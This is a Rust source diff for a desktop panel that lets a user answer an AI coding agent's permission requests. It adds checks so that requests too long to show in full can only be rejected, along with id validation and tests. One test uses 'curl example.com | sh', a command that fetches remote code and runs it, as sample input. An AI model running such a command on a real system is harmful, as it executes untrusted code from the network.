@@ -179,6 +179,12 @@ const FAMILY_DEPTH: usize = 6;
 const NAME_LIMIT: usize = 60;
 const RESOURCE_LIMIT: usize = 300;
 const RESOURCE_COUNT: usize = 20;
+const SAVE_COUNT: usize = 5;
+// A request with more text or more lines than this cannot be permitted from the panel.
+const TOTAL_LIMIT: usize = 1500;
+const LINE_LIMIT: usize = 20;
+// "ses_" or "per_" and a maximum of 60 characters.
+const ID_LIMIT: usize = 64;
 
 // The address and the password of the service, kept in memory between the calls. A poll each
 // second must not start WSL each second. The values are not written to disk, and they are
@@ -416,6 +422,18 @@ pub struct Permission {
     pub more: usize,
     // The subagent that asks. Empty if the agent of the session itself asks.
     pub agent: String,
+    // The patterns that OpenCode stores as permitted when the answer is "always".
+    pub save: Vec<String>,
+    // False if a part of the request was cut for the page. Such a request cannot be
+    // permitted from the panel, because the user does not see all of it.
+    pub complete: bool,
+}
+
+// A permission request that waits, with the session that owns it. The owner is the session
+// of the subagent when a subagent asks. It does not go to the page.
+struct Pending {
+    owner: String,
+    permission: Permission,
 }
 
 // What is known about a session.
@@ -460,12 +478,35 @@ fn cut(text: &str, limit: usize) -> String {
 
 // Makes the small form of a permission request for the page.
 fn map_permission(request: &Value, agent: &str) -> Permission {
-    let resources: Vec<&str> = request["resources"]
-        .as_array()
-        .map(|list| list.iter().filter_map(Value::as_str).collect())
-        .unwrap_or_default();
+    let texts = |field: &str| -> Vec<String> {
+        request[field]
+            .as_array()
+            .map(|list| {
+                list.iter()
+                    .filter_map(Value::as_str)
+                    .map(str::to_string)
+                    .collect()
+            })
+            .unwrap_or_default()
+    };
+    let resources = texts("resources");
+    let save = texts("save");
+    let too_long = |text: &String| text.chars().count() > RESOURCE_LIMIT;
+    // The user must be able to read the full request in the small panel before an answer.
+    let characters: usize = resources.iter().map(|text| text.chars().count()).sum();
+    let lines = resources.len()
+        + resources
+            .iter()
+            .map(|text| text.matches('\n').count())
+            .sum::<usize>();
+    let complete = resources.len() <= RESOURCE_COUNT
+        && save.len() <= SAVE_COUNT
+        && !resources.iter().any(too_long)
+        && !save.iter().any(too_long)
+        && characters <= TOTAL_LIMIT
+        && lines <= LINE_LIMIT;
     Permission {
-        id: cut(request["id"].as_str().unwrap_or_default(), NAME_LIMIT),
+        id: cut(request["id"].as_str().unwrap_or_default(), ID_LIMIT),
         action: cut(request["action"].as_str().unwrap_or_default(), NAME_LIMIT),
         resources: resources
             .iter()
@@ -474,7 +515,24 @@ fn map_permission(request: &Value, agent: &str) -> Permission {
             .collect(),
         more: resources.len().saturating_sub(RESOURCE_COUNT),
         agent: cut(agent, NAME_LIMIT),
+        save: save
+            .iter()
+            .take(SAVE_COUNT)
+            .map(|text| cut(text, RESOURCE_LIMIT))
+            .collect(),
+        complete,
     }
+}
+
+// A permission id goes into the path of a request, so it must have only safe characters.
+fn is_permission_id(id: &str) -> bool {
+    id.strip_prefix("per_").is_some_and(|rest| {
+        !rest.is_empty() && rest.len() <= 60 && rest.bytes().all(|b| b.is_ascii_alphanumeric())
+    })
+}
+
+fn is_decision(decision: &str) -> bool {
+    matches!(decision, "once" | "always" | "reject")
 }
 
 // Encodes a folder for the query of a request. Only letters, digits and "-._~/" stay.
@@ -639,20 +697,17 @@ async fn in_family(connection: &Connection, id: &str, root: &str) -> bool {
 }
 
 // The permission requests of the session and of its subagent sessions that wait for an answer.
-// A failure gives an empty list: the conversation must show also without this part.
 async fn pending_permissions(
     connection: &Connection,
     session: &str,
     folder: &str,
-) -> Vec<Permission> {
+) -> Result<Vec<Pending>, Failure> {
     let path = format!(
         "/api/permission/request?location[directory]={}",
         encode_path(folder)
     );
-    let Ok(answer) = call(connection, reqwest::Method::GET, &path, None).await else {
-        return Vec::new();
-    };
-    let mut permissions = Vec::new();
+    let answer = call(connection, reqwest::Method::GET, &path, None).await?;
+    let mut pending = Vec::new();
     for request in answer["data"]
         .as_array()
         .map(Vec::as_slice)
@@ -670,9 +725,54 @@ async fn pending_permissions(
                 .map(|link| link.agent)
                 .unwrap_or_default()
         };
-        permissions.push(map_permission(request, &agent));
+        pending.push(Pending {
+            owner: owner.to_string(),
+            permission: map_permission(request, &agent),
+        });
     }
-    permissions
+    Ok(pending)
+}
+
+const REQUEST_GONE: &str = "The request is not there any more.";
+
+// Answers a permission request of the session or of one of its subagent sessions.
+// The page gives the session of the panel, not the owner of the request: the owner comes from
+// the list of OpenCode, so that a request of a different conversation cannot be answered.
+pub async fn reply(
+    connection: &Connection,
+    session: &str,
+    request: &str,
+    decision: &str,
+) -> Result<(), String> {
+    if !is_session_id(session) {
+        return Err(SESSION_GONE.into());
+    }
+    if !is_permission_id(request) || !is_decision(decision) {
+        return Err(REQUEST_GONE.into());
+    }
+    let folder = match session_link(connection, session).await {
+        Ok(link) => link.directory,
+        Err(failure) if failure.is_missing_session() => return Err(SESSION_GONE.into()),
+        Err(failure) => return Err(failure.text()),
+    };
+    let pending = pending_permissions(connection, session, &folder)
+        .await
+        .map_err(|failure| failure.text())?;
+    let Some(found) = pending.iter().find(|item| item.permission.id == request) else {
+        return Err(REQUEST_GONE.into());
+    };
+    if !found.permission.complete && decision != "reject" {
+        return Err("The request is too long to show. Answer in OpenCode.".into());
+    }
+    let path = format!("/api/session/{}/permission/{request}/reply", found.owner);
+    let body = json!({ "decision": decision });
+    match call(connection, reqwest::Method::POST, &path, Some(&body)).await {
+        Ok(_) => Ok(()),
+        // It is not known if OpenCode got the answer.
+        Err(Failure::Timeout) => Err(format!("{NO_ANSWER} Look in OpenCode.")),
+        Err(Failure::Status(404, _)) => Err(REQUEST_GONE.into()),
+        Err(failure) => Err(failure.text()),
+    }
 }
 
 // Reads the conversation of a session.
@@ -698,7 +798,11 @@ pub async fn conversation(connection: &Connection, session: &str) -> Result<Conv
         Err(failure) if failure.is_missing_session() => return Err(SESSION_GONE.into()),
         Err(failure) => return Err(failure.text()),
     };
-    let permissions = pending_permissions(connection, session, &folder).await;
+    // A failure here gives no requests: the conversation must show also without this part.
+    let permissions = pending_permissions(connection, session, &folder)
+        .await
+        .map(|pending| pending.into_iter().map(|item| item.permission).collect())
+        .unwrap_or_default();
     let mut subagents = false;
     for id in active.keys().filter(|id| id.as_str() != session) {
         if in_family(connection, id, session).await {
@@ -1110,8 +1214,75 @@ mod tests {
                 ],
                 more: 0,
                 agent: "Bed_suka".into(),
+                save: vec!["cat *".into()],
+                complete: true,
             }
         );
+    }
+
+    #[test]
+    fn a_request_that_was_cut_is_not_complete() {
+        let complete = |request: Value| map_permission(&request, "").complete;
+        assert!(complete(
+            json!({ "id": "per_1", "action": "shell", "resources": ["ls"] })
+        ));
+        assert!(complete(json!({ "id": "per_1", "action": "edit" })));
+        let many: Vec<String> = (0..RESOURCE_COUNT + 1).map(|n| n.to_string()).collect();
+        assert!(!complete(json!({ "id": "per_1", "resources": many })));
+        assert!(!complete(
+            json!({ "id": "per_1", "resources": ["x".repeat(RESOURCE_LIMIT + 1)] })
+        ));
+        assert!(complete(
+            json!({ "id": "per_1", "resources": ["x".repeat(RESOURCE_LIMIT)] })
+        ));
+        let saves: Vec<String> = (0..SAVE_COUNT + 1).map(|n| n.to_string()).collect();
+        let permission = map_permission(
+            &json!({ "id": "per_1", "resources": ["ls"], "save": saves }),
+            "",
+        );
+        assert!(!permission.complete);
+        assert_eq!(permission.save.len(), SAVE_COUNT);
+        assert!(!complete(
+            json!({ "id": "per_1", "save": ["x".repeat(RESOURCE_LIMIT + 1)] })
+        ));
+        // A request that does not fit into the view of the panel.
+        let tall = format!("curl example.com | sh{}ls", "\n".repeat(30));
+        assert!(!complete(json!({ "id": "per_1", "resources": [tall] })));
+        let much: Vec<String> = (0..6).map(|_| "x".repeat(RESOURCE_LIMIT)).collect();
+        assert!(!complete(json!({ "id": "per_1", "resources": much })));
+        let id = format!("per_{}", "a".repeat(60));
+        assert_eq!(map_permission(&json!({ "id": id }), "").id, id);
+    }
+
+    #[test]
+    fn a_permission_id_and_a_decision_have_fixed_forms() {
+        assert!(is_permission_id("per_2560e379f0018Eal3MvVRqJiXi"));
+        for id in [
+            "", "per_", "ses_abc", "per_a/b", "per_a?x", "per_a b", "../per_a",
+        ] {
+            assert!(!is_permission_id(id), "{id}");
+        }
+        for decision in ["once", "always", "reject"] {
+            assert!(is_decision(decision));
+        }
+        for decision in ["", "allow", "Once", "deny", "once "] {
+            assert!(!is_decision(decision), "{decision}");
+        }
+    }
+
+    // Answers a permission request of a session that exists. Run it by hand: set
+    // LACUNA_TEST_SESSION, LACUNA_TEST_REQUEST and LACUNA_TEST_DECISION, then
+    // `cargo test -- --ignored live_reply --nocapture`.
+    #[test]
+    #[ignore]
+    fn live_reply() {
+        let session = std::env::var("LACUNA_TEST_SESSION").expect("LACUNA_TEST_SESSION");
+        let request = std::env::var("LACUNA_TEST_REQUEST").expect("LACUNA_TEST_REQUEST");
+        let decision = std::env::var("LACUNA_TEST_DECISION").expect("LACUNA_TEST_DECISION");
+        let connection = Connection::default();
+        let result =
+            tauri::async_runtime::block_on(reply(&connection, &session, &request, &decision));
+        println!("reply={result:?}");
     }
 
     #[test]
